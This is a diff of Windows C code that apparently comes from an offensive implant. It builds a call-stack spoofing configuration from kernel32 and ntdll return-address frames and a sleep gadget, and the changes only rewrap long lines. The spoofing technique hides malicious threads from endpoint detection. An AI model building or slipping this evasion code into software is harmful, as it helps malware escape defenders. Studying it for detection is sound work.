@@ -484,7 +484,8 @@ static VOID CollectExportedCallFrames(
         }
 
         PVOID retAddr = NULL;
-        if (!FindCallAfterInFunc(modBase, imageSize, textStart, textEnd, rf, prologSize, &retAddr) || retAddr == excludeRet) {
+        if (!FindCallAfterInFunc(modBase, imageSize, textStart, textEnd, rf, prologSize, &retAddr) ||
+            retAddr == excludeRet) {
             continue;
         }
 
@@ -539,7 +540,8 @@ static VOID CollectCleanCallFrames(
         }
 
         PVOID retAddr = NULL;
-        if (FindCallAfterInFunc(modBase, imageSize, textStart, textEnd, rf, prologSize, &retAddr) && retAddr != excludeRet) {
+        if (FindCallAfterInFunc(modBase, imageSize, textStart, textEnd, rf, prologSize, &retAddr) &&
+            retAddr != excludeRet) {
             pool[*ioCount].RetAddr = retAddr;
             pool[*ioCount].FrameSize = frameSize;
             (*ioCount)++;
@@ -612,11 +614,15 @@ BOOL InitSpoofConfig(VOID) {
         FindSleepRetFrame(pNtdll, &cfg.SleepRetGadget, &cfg.SleepFrameSize) &&
         ResolveAnchorFrame(pKernel32, (PVOID)API.BaseThreadInitThunk, &cfg.BaseThreadRet, &cfg.BaseThreadSize) &&
         ResolveAnchorFrame(pNtdll, (PVOID)API.RtlUserThreadStart, &cfg.RtlThreadRet, &cfg.RtlThreadSize)) {
-        CollectExportedCallFrames(pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
-        CollectExportedCallFrames(pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+        CollectExportedCallFrames(
+            pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+        CollectExportedCallFrames(
+            pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
         if (cfg.Frame1PoolCount == 0) {
-            CollectCleanCallFrames(pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
-            CollectCleanCallFrames(pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+            CollectCleanCallFrames(
+                pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+            CollectCleanCallFrames(
+                pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
         }
         if (cfg.Frame1PoolCount > 0) {
             cfg.Frame1RetAddr = cfg.Frame1Pool[0].RetAddr;
